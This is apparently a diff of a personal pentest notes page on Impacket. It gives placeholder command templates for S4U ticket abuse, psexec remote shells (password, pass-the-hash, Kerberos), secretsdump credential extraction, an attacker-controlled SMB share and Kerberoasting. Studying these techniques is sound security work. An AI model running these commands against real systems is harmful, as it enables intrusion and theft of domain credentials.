@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:46 -->
+<!-- 2026-12-01 Tue 21:30 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Impacket</title>
@@ -868,17 +868,17 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org9818897">Installation</a></li>
-<li><a href="#org74fabf7">Key Scripts</a>
+<li><a href="#org7479b6d">Installation</a></li>
+<li><a href="#orgcfc12ec">Key Scripts</a>
 <ul>
-<li><a href="#orga98e973">getST — constrained delegation / S4U ticket abuse</a></li>
-<li><a href="#org7250ece">psexec — remote command execution / shell</a></li>
-<li><a href="#org7702a2f">secretsdump — credential/hash extraction</a></li>
-<li><a href="#org0d61064">smbserver — quick attacker-controlled SMB share</a></li>
-<li><a href="#orgff1d187">GetUserSPNs — Kerberoasting</a></li>
+<li><a href="#orgfc23783">getST — constrained delegation / S4U ticket abuse</a></li>
+<li><a href="#org4c0f6c9">psexec — remote command execution / shell</a></li>
+<li><a href="#org5a8d51b">secretsdump — credential/hash extraction</a></li>
+<li><a href="#org19b66d0">smbserver — quick attacker-controlled SMB share</a></li>
+<li><a href="#org6fc0929">GetUserSPNs — Kerberoasting</a></li>
 </ul>
 </li>
-<li><a href="#org381639b">Tips</a></li>
+<li><a href="#orgbff7239">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -896,22 +896,22 @@ Related: [[Denote query for ‘20260721T210000’]]
          <a href="20260314T005731--mimikatz__cybersecurity_tool.html">Mimikatz</a>
          <a href="pentest/20260721T183858--proxy-ctf__ctf.html">Proxy CTF</a>
 </p>
-<div id="outline-container-org9818897" class="outline-2">
-<h2 id="org9818897">Installation</h2>
-<div class="outline-text-2" id="text-org9818897">
+<div id="outline-container-org7479b6d" class="outline-2">
+<h2 id="org7479b6d">Installation</h2>
+<div class="outline-text-2" id="text-org7479b6d">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8e271d73970946fd98ec65e1aa8ea67d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_04fc29444e2e4bf6a17aa7aa45cd0aeb>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8e271d73970946fd98ec65e1aa8ea67d=document.querySelector('button[name=btn_8e271d73970946fd98ec65e1aa8ea67d]');
-copyBtnbtn_8e271d73970946fd98ec65e1aa8ea67d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`pipx install impacket\n# or\npip install impacket --break-system-packages\n`);copyBtnbtn_8e271d73970946fd98ec65e1aa8ea67d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8e271d73970946fd98ec65e1aa8ea67d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_04fc29444e2e4bf6a17aa7aa45cd0aeb=document.querySelector('button[name=btn_04fc29444e2e4bf6a17aa7aa45cd0aeb]');
+copyBtnbtn_04fc29444e2e4bf6a17aa7aa45cd0aeb.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`pipx install impacket\n# or\npip install impacket --break-system-packages\n`);copyBtnbtn_04fc29444e2e4bf6a17aa7aa45cd0aeb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_04fc29444e2e4bf6a17aa7aa45cd0aeb.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">pipx install impacket
+<pre class="src src-shell"><code>pipx install impacket
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">or
 </span>pip install impacket --break-system-packages
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -921,25 +921,25 @@ a cloned repo.
 </p>
 </div>
 </div>
-<div id="outline-container-org74fabf7" class="outline-2">
-<h2 id="org74fabf7">Key Scripts</h2>
-<div class="outline-text-2" id="text-org74fabf7">
+<div id="outline-container-orgcfc12ec" class="outline-2">
+<h2 id="orgcfc12ec">Key Scripts</h2>
+<div class="outline-text-2" id="text-orgcfc12ec">
 </div>
-<div id="outline-container-orga98e973" class="outline-3">
-<h3 id="orga98e973">getST — constrained delegation / S4U ticket abuse</h3>
-<div class="outline-text-3" id="text-orga98e973">
+<div id="outline-container-orgfc23783" class="outline-3">
+<h3 id="orgfc23783">getST — constrained delegation / S4U ticket abuse</h3>
+<div class="outline-text-3" id="text-orgfc23783">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_92ea812abd214140aa0a921a270531b8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_eb88984db5c840ac8ba1a8c9071d6acb>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_92ea812abd214140aa0a921a270531b8=document.querySelector('button[name=btn_92ea812abd214140aa0a921a270531b8]');
-copyBtnbtn_92ea812abd214140aa0a921a270531b8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`impacket-getST -spn <service>/<host> -impersonate <target_user> \\\n  <domain>/<account>:'<password>' -dc-ip $DC\n`);copyBtnbtn_92ea812abd214140aa0a921a270531b8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_92ea812abd214140aa0a921a270531b8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_eb88984db5c840ac8ba1a8c9071d6acb=document.querySelector('button[name=btn_eb88984db5c840ac8ba1a8c9071d6acb]');
+copyBtnbtn_eb88984db5c840ac8ba1a8c9071d6acb.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`impacket-getST -spn <service>/<host> -impersonate <target_user> \\\n  <domain>/<account>:'<password>' -dc-ip $DC\n`);copyBtnbtn_eb88984db5c840ac8ba1a8c9071d6acb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_eb88984db5c840ac8ba1a8c9071d6acb.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">impacket-getST -spn &lt;service&gt;/&lt;host&gt; -impersonate &lt;target_user&gt; <span style="color: #2fafff;">\</span>
+<pre class="src src-shell"><code>impacket-getST -spn &lt;service&gt;/&lt;host&gt; -impersonate &lt;target_user&gt; <span style="color: #2fafff;">\</span>
   &lt;domain&gt;/&lt;account&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span> -dc-ip $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -949,19 +949,19 @@ abuse chain.
 </p>
 </div>
 </div>
-<div id="outline-container-org7250ece" class="outline-3">
-<h3 id="org7250ece">psexec — remote command execution / shell</h3>
-<div class="outline-text-3" id="text-org7250ece">
+<div id="outline-container-org4c0f6c9" class="outline-3">
+<h3 id="org4c0f6c9">psexec — remote command execution / shell</h3>
+<div class="outline-text-3" id="text-org4c0f6c9">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8d480e9bf0dd40968dff5ce90d46a5be>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_989e77bc30b84120a495f64dedcb2936>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8d480e9bf0dd40968dff5ce90d46a5be=document.querySelector('button[name=btn_8d480e9bf0dd40968dff5ce90d46a5be]');
-copyBtnbtn_8d480e9bf0dd40968dff5ce90d46a5be.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# password auth\nimpacket-psexec <domain>/<user>:'<password>'@$IP\n\n# pass the hash\nimpacket-psexec -hashes :<ntlm_hash> <domain>/<user>@$IP\n\n# using a Kerberos ticket (from getST or similar)\nexport KRB5CCNAME=<ticket>.ccache\nimpacket-psexec -k -no-pass $IP\n`);copyBtnbtn_8d480e9bf0dd40968dff5ce90d46a5be.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8d480e9bf0dd40968dff5ce90d46a5be.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_989e77bc30b84120a495f64dedcb2936=document.querySelector('button[name=btn_989e77bc30b84120a495f64dedcb2936]');
+copyBtnbtn_989e77bc30b84120a495f64dedcb2936.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# password auth\nimpacket-psexec <domain>/<user>:'<password>'@$IP\n\n# pass the hash\nimpacket-psexec -hashes :<ntlm_hash> <domain>/<user>@$IP\n\n# using a Kerberos ticket (from getST or similar)\nexport KRB5CCNAME=<ticket>.ccache\nimpacket-psexec -k -no-pass $IP\n`);copyBtnbtn_989e77bc30b84120a495f64dedcb2936.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_989e77bc30b84120a495f64dedcb2936.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">password auth
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">password auth
 </span>impacket-psexec &lt;domain&gt;/&lt;user&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span>@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">pass the hash
@@ -970,43 +970,43 @@ let res = copyTextToClipboard(`# password auth\nimpacket-psexec <domain>/<user>:
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">using a Kerberos ticket (from getST or similar)
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">export</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">KRB5CCNAME</span>=&lt;ticket&gt;.ccache
 impacket-psexec -k -no-pass $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org7702a2f" class="outline-3">
-<h3 id="org7702a2f">secretsdump — credential/hash extraction</h3>
-<div class="outline-text-3" id="text-org7702a2f">
+<div id="outline-container-org5a8d51b" class="outline-3">
+<h3 id="org5a8d51b">secretsdump — credential/hash extraction</h3>
+<div class="outline-text-3" id="text-org5a8d51b">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_2e78a7c9fb0143818d65227268a780f1>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f5f56b918ebb4eadbc25af2b6bb6414f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2e78a7c9fb0143818d65227268a780f1=document.querySelector('button[name=btn_2e78a7c9fb0143818d65227268a780f1]');
-copyBtnbtn_2e78a7c9fb0143818d65227268a780f1.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`impacket-secretsdump <domain>/<user>:'<password>'@$IP\nimpacket-secretsdump -just-dc <domain>/<user>:'<password>'@$DC\nimpacket-secretsdump -k -no-pass $DC   # via loaded Kerberos ticket\n`);copyBtnbtn_2e78a7c9fb0143818d65227268a780f1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2e78a7c9fb0143818d65227268a780f1.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f5f56b918ebb4eadbc25af2b6bb6414f=document.querySelector('button[name=btn_f5f56b918ebb4eadbc25af2b6bb6414f]');
+copyBtnbtn_f5f56b918ebb4eadbc25af2b6bb6414f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`impacket-secretsdump <domain>/<user>:'<password>'@$IP\nimpacket-secretsdump -just-dc <domain>/<user>:'<password>'@$DC\nimpacket-secretsdump -k -no-pass $DC   # via loaded Kerberos ticket\n`);copyBtnbtn_f5f56b918ebb4eadbc25af2b6bb6414f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f5f56b918ebb4eadbc25af2b6bb6414f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">impacket-secretsdump &lt;domain&gt;/&lt;user&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span>@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>
+<pre class="src src-shell"><code>impacket-secretsdump &lt;domain&gt;/&lt;user&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span>@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">IP</span>
 impacket-secretsdump -just-dc &lt;domain&gt;/&lt;user&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span>@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC</span>
 impacket-secretsdump -k -no-pass $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC</span>   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">via loaded Kerberos ticket</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org0d61064" class="outline-3">
-<h3 id="org0d61064">smbserver — quick attacker-controlled SMB share</h3>
-<div class="outline-text-3" id="text-org0d61064">
+<div id="outline-container-org19b66d0" class="outline-3">
+<h3 id="org19b66d0">smbserver — quick attacker-controlled SMB share</h3>
+<div class="outline-text-3" id="text-org19b66d0">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1b7c4c55ab484284aa7ac5e6f40b12d1>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1a50f28e1ab24a868730d4eb97528809>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1b7c4c55ab484284aa7ac5e6f40b12d1=document.querySelector('button[name=btn_1b7c4c55ab484284aa7ac5e6f40b12d1]');
-copyBtnbtn_1b7c4c55ab484284aa7ac5e6f40b12d1.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sudo impacket-smbserver -smb2support <sharename> $(pwd)\n`);copyBtnbtn_1b7c4c55ab484284aa7ac5e6f40b12d1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1b7c4c55ab484284aa7ac5e6f40b12d1.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1a50f28e1ab24a868730d4eb97528809=document.querySelector('button[name=btn_1a50f28e1ab24a868730d4eb97528809]');
+copyBtnbtn_1a50f28e1ab24a868730d4eb97528809.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sudo impacket-smbserver -smb2support <sharename> $(pwd)\n`);copyBtnbtn_1a50f28e1ab24a868730d4eb97528809.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1a50f28e1ab24a868730d4eb97528809.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">sudo impacket-smbserver -smb2support &lt;sharename&gt; $(<span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">pwd</span>)
-</pre>
+<pre class="src src-shell"><code>sudo impacket-smbserver -smb2support &lt;sharename&gt; $(<span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">pwd</span>)
+</code></pre>
 </div></div>
 
 <p>
@@ -1016,27 +1016,27 @@ authentication (see
 </p>
 </div>
 </div>
-<div id="outline-container-orgff1d187" class="outline-3">
-<h3 id="orgff1d187">GetUserSPNs — Kerberoasting</h3>
-<div class="outline-text-3" id="text-orgff1d187">
+<div id="outline-container-org6fc0929" class="outline-3">
+<h3 id="org6fc0929">GetUserSPNs — Kerberoasting</h3>
+<div class="outline-text-3" id="text-org6fc0929">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f9ff9dc3d2bb481798ba1c10d14a53ad>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_642a73f56d7e45dca3c1e633353bafbd>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f9ff9dc3d2bb481798ba1c10d14a53ad=document.querySelector('button[name=btn_f9ff9dc3d2bb481798ba1c10d14a53ad]');
-copyBtnbtn_f9ff9dc3d2bb481798ba1c10d14a53ad.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`impacket-GetUserSPNs <domain>/<user>:'<password>' -dc-ip $DC -request\n`);copyBtnbtn_f9ff9dc3d2bb481798ba1c10d14a53ad.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f9ff9dc3d2bb481798ba1c10d14a53ad.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_642a73f56d7e45dca3c1e633353bafbd=document.querySelector('button[name=btn_642a73f56d7e45dca3c1e633353bafbd]');
+copyBtnbtn_642a73f56d7e45dca3c1e633353bafbd.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`impacket-GetUserSPNs <domain>/<user>:'<password>' -dc-ip $DC -request\n`);copyBtnbtn_642a73f56d7e45dca3c1e633353bafbd.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_642a73f56d7e45dca3c1e633353bafbd.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">impacket-GetUserSPNs &lt;domain&gt;/&lt;user&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span> -dc-ip $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC</span> -request
-</pre>
+<pre class="src src-shell"><code>impacket-GetUserSPNs &lt;domain&gt;/&lt;user&gt;:<span style="color: var(--clr-string); background-color: var(--bg-string);">'&lt;password&gt;'</span> -dc-ip $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC</span> -request
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org381639b" class="outline-2">
-<h2 id="org381639b">Tips</h2>
-<div class="outline-text-2" id="text-org381639b">
+<div id="outline-container-orgbff7239" class="outline-2">
+<h2 id="orgbff7239">Tips</h2>
+<div class="outline-text-2" id="text-orgbff7239">
 <ul class="org-ul">
 <li><code>-k -no-pass</code> pattern is consistent across scripts for using a
 loaded Kerberos ticket (<code>$KRB5CCNAME</code>) instead of a
